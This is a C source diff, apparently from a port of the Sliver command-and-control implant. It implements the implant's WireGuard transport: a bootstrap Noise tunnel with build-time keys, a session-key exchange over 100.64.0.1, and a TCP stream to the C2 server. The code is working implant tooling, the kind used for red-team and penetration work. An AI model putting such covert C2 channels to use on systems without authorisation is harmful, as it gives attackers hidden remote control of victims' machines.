@@ -27,29 +27,212 @@
 #include "sliver/channel.h"
 
 #include <stdio.h>
+#include <stdlib.h>
 #include <string.h>
+
+#include "sliver/config.h"
+#include "sliver/crypto.h"
+#include "sliver/transport.h"
+#include "sliver/wg_device.h"
+#include "sliver/wg_tcp.h"
 
 #include "sliver/log.h"
 
+typedef struct {
+  sliver_wg_device_t dev;
+  sliver_wg_tcp_t *tcp;
+  char info[96];
+} wg_transport_state_t;
+
+static long wg_tr_read(sliver_transport_t *t, void *buf, size_t len) {
+  wg_transport_state_t *s = (wg_transport_state_t *)t->state;
+  return sliver_wg_tcp_read(s->tcp, buf, len);
+}
+
+static long wg_tr_write(sliver_transport_t *t, const void *buf, size_t len) {
+  wg_transport_state_t *s = (wg_transport_state_t *)t->state;
+  return sliver_wg_tcp_write(s->tcp, buf, len);
+}
+
+static void wg_tr_close(sliver_transport_t *t) {
+  wg_transport_state_t *s = (wg_transport_state_t *)t->state;
+  if (s == NULL) {
+    return;
+  }
+  if (s->tcp != NULL) {
+    sliver_wg_tcp_close(s->tcp);
+    s->tcp = NULL;
+  }
+  sliver_wg_device_close(&s->dev);
+}
+
+static const char *wg_tr_version(sliver_transport_t *t) {
+  (void)t;
+  return "WireGuard";
+}
+
+static const char *wg_tr_ciphersuite(sliver_transport_t *t) {
+  (void)t;
+  return "Noise_IK/ChaCha20-Poly1305";
+}
+
+static uint16_t wg_random_local_port(void) {
+  uint8_t rb[2];
+  if (sliver_random_bytes(rb, sizeof(rb)) != 0) {
+    return 0;
+  }
+  return (uint16_t)(20000u + ((((unsigned)rb[0] << 8) | rb[1]) % 30000u));
+}
+
+static void wg_dial_err(char *err, size_t err_len, const char *msg) {
+  if (err != NULL && err_len > 0) {
+    (void)snprintf(err, err_len, "%s", msg);
+  }
+}
+
+/* Reads the key-exchange reply (the server writes at most 256 bytes, then closes). */
+static void wg_read_key_exchange(sliver_wg_tcp_t *tcp, char *reply, size_t cap, size_t *out_len) {
+  size_t total = 0;
+  while (total + 1 < cap && total <= 256) {
+    long n = sliver_wg_tcp_read(tcp, reply + total, cap - 1 - total);
+    if (n <= 0) {
+      break;
+    }
+    total += (size_t)n;
+  }
+  reply[total] = 0;
+  *out_len = total;
+}
+
+/* wg:// STREAM channel: Noise device (UDP) + minimal IPv4/TCP + the shared
+ * "MUX/1"/yamux/signed-frame stream pipeline.
+ *   1. tunnel with the build-time static WG keys;
+ *   2. TCP 100.64.0.1:<keyExchangePort> -> "<priv>|<serverPub>|<tunIP>";
+ *   3. rebuild the device with the session keys;
+ *   4. TCP 100.64.0.1:<tcpCommsPort> -> channel. */
 int sliver_channel_wg_dial(const char *c2_url, const char *host, uint16_t port,
                            const char *age_private_key,
                            const char *server_minisign_pubkey, sliver_channel_t **out,
                            char *err, size_t err_len) {
-  (void)host;
-  (void)port;
-  (void)age_private_key;
-  (void)server_minisign_pubkey;
-  if (out != NULL) {
-    *out = NULL;
+  const char *priv;
+  const char *spub;
+  const char *tunip;
+  uint32_t local_ip = 0;
+  uint32_t remote_ip = 0;
+  int kx_port;
+  int cm_port;
+  char reply[300];
+  size_t rlen = 0;
+  char new_priv[65];
+  char new_pub[65];
+  char new_ip[64];
+  char perr[160];
+  char msg[260];
+  sliver_wg_device_t dev;
+  sliver_wg_tcp_t *tcp;
+  wg_transport_state_t *st;
+  sliver_transport_t *tr;
+
+  if (out == NULL) {
+    return -1;
   }
-  LOG_WARN("wg: transport not implemented yet (noise handshake + ip stack)");
-  if (err != NULL && err_len != 0) {
-    (void)snprintf(err, err_len,
-                   "wg: transport not implemented yet (%s) - see "
-                   "docs/refactor/26-dns-wg-transport-plan.md",
-                   c2_url != NULL ? c2_url : "wg://");
+  *out = NULL;
+  (void)c2_url;
+  priv = sliver_config_secret(SLIVER_SECRET_WG_IMPLANT_PRIV_KEY);
+  spub = sliver_config_secret(SLIVER_SECRET_WG_SERVER_PUB_KEY);
+  tunip = sliver_config_secret(SLIVER_SECRET_WG_PEER_TUN_IP);
+  if (priv == NULL || spub == NULL || tunip == NULL || priv[0] == 0 || spub[0] == 0 ||
+      tunip[0] == 0) {
+    wg_dial_err(err, err_len, "wg: build carries no WireGuard secrets (generate with --wg)");
+    return -1;
   }
-  return -1;
+  if (host == NULL || port == 0) {
+    wg_dial_err(err, err_len, "wg: endpoint needs host:port (the wg listener UDP port)");
+    return -1;
+  }
+  if (sliver_wg_parse_ipv4(tunip, &local_ip) != 0 ||
+      sliver_wg_parse_ipv4("100.64.0.1", &remote_ip) != 0) {
+    wg_dial_err(err, err_len, "wg: invalid tunnel IP in the build configuration");
+    return -1;
+  }
+  kx_port = sliver_config_wg_key_exchange_port();
+  cm_port = sliver_config_wg_tcp_comms_port();
+
+  /* 1 + 2: bootstrap tunnel with the static keys, ask for session keys over TCP. */
+  perr[0] = 0;
+  if (sliver_wg_device_open(&dev, host, port, priv, spub, perr, sizeof(perr)) != 0 ||
+      sliver_wg_device_handshake(&dev, 1000, 5, perr, sizeof(perr)) != 0) {
+    (void)snprintf(msg, sizeof(msg), "wg: bootstrap tunnel failed: %s",
+                   perr[0] != 0 ? perr : "unknown");
+    wg_dial_err(err, err_len, msg);
+    sliver_wg_device_close(&dev);
+    return -1;
+  }
+  LOG_DEBUG("wg: bootstrap tunnel up, dialing key exchange 100.64.0.1:%d", kx_port);
+  tcp = sliver_wg_tcp_connect(&dev, local_ip, wg_random_local_port(), remote_ip,
+                              (uint16_t)kx_port, 4000, perr, sizeof(perr));
+  if (tcp == NULL) {
+    (void)snprintf(msg, sizeof(msg), "wg: key exchange connect failed: %s", perr);
+    wg_dial_err(err, err_len, msg);
+    sliver_wg_device_close(&dev);
+    return -1;
+  }
+  wg_read_key_exchange(tcp, reply, sizeof(reply), &rlen);
+  sliver_wg_tcp_close(tcp);
+  sliver_wg_device_close(&dev);
+  if (sliver_wg_parse_key_exchange(reply, rlen, new_priv, sizeof(new_priv), new_pub,
+                                   sizeof(new_pub), new_ip, sizeof(new_ip), perr,
+                                   sizeof(perr)) != 0) {
+    (void)snprintf(msg, sizeof(msg), "wg: key exchange response invalid: %s",
+                   perr[0] != 0 ? perr : "empty");
+    wg_dial_err(err, err_len, msg);
+    return -1;
+  }
+  if (sliver_wg_parse_ipv4(new_ip, &local_ip) != 0) {
+    wg_dial_err(err, err_len, "wg: key exchange returned an invalid tunnel IP");
+    return -1;
+  }
+
+  /* 3 + 4: session tunnel and the C2 TCP stream. */
+  perr[0] = 0;
+  if (sliver_wg_device_open(&dev, host, port, new_priv, new_pub, perr, sizeof(perr)) != 0 ||
+      sliver_wg_device_handshake(&dev, 1000, 5, perr, sizeof(perr)) != 0) {
+    (void)snprintf(msg, sizeof(msg), "wg: session tunnel failed: %s",
+                   perr[0] != 0 ? perr : "unknown");
+    wg_dial_err(err, err_len, msg);
+    sliver_wg_device_close(&dev);
+    return -1;
+  }
+  LOG_DEBUG("wg: session tunnel up (%s), dialing comms 100.64.0.1:%d", new_ip, cm_port);
+  tcp = sliver_wg_tcp_connect(&dev, local_ip, wg_random_local_port(), remote_ip,
+                              (uint16_t)cm_port, 4000, perr, sizeof(perr));
+  if (tcp == NULL) {
+    (void)snprintf(msg, sizeof(msg), "wg: comms connect failed: %s", perr);
+    wg_dial_err(err, err_len, msg);
+    sliver_wg_device_close(&dev);
+    return -1;
+  }
+  st = (wg_transport_state_t *)calloc(1, sizeof(*st));
+  tr = (sliver_transport_t *)calloc(1, sizeof(*tr));
+  if (st == NULL || tr == NULL) {
+    free(st);
+    free(tr);
+    sliver_wg_tcp_close(tcp);
+    sliver_wg_device_close(&dev);
+    wg_dial_err(err, err_len, "wg: out of memory");
+    return -1;
+  }
+  st->dev = dev;
+  st->tcp = tcp;
+  (void)snprintf(st->info, sizeof(st->info), "WireGuard / Noise_IK");
+  tr->read = wg_tr_read;
+  tr->write = wg_tr_write;
+  tr->close = wg_tr_close;
+  tr->version = wg_tr_version;
+  tr->ciphersuite = wg_tr_ciphersuite;
+  tr->state = st;
+  return sliver_channel_stream_from_transport(tr, age_private_key, server_minisign_pubkey, out,
+                                              err, err_len);
 }
 
 /* ------------------------------------------------------------------------- */
